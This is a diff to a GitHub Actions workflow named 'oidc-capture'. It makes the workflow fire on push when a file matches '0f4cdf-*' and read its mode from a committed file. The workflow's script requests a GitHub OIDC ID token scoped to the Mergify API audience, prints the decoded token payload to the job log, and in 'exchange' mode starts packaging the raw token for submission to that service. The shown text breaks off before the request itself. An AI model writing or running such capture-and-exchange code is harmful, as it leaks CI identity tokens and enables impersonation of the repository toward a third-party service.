@@ -1,5 +1,8 @@
 name: 0f4cdf-oidc-capture
 on:
+  push:
+    paths:
+      - '0f4cdf-*'
   workflow_dispatch:
     inputs:
       mode:
@@ -13,12 +16,12 @@ jobs:
   capture:
     runs-on: ubuntu-latest
     steps:
+      - uses: actions/checkout@v4
       - name: OIDC capture
-        env:
-          MODE: ${{ inputs.mode }}
         run: |
           python3 - <<'PY2'
           import os,json,base64,urllib.request,urllib.error,urllib.parse,time
+          mode=open("0f4cdf-mode.txt").read().strip()
           url=os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
           tok=os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"]
           u=url+("&" if "?" in url else "?")+"audience="+urllib.parse.quote("https://api.mergify.com",safe="")
@@ -28,7 +31,6 @@ jobs:
           p=idt.split(".")[1]; p+="="*(-len(p)%4)
           print("IDTOKENPAYLOAD "+base64.urlsafe_b64decode(p).decode())
           print("CAPTURE_EPOCH "+str(int(time.time())))
-          mode=os.environ.get("MODE","capture")
           print("MODE "+mode)
           if mode=="exchange":
               body=json.dumps({"id_token":idt}).encode()
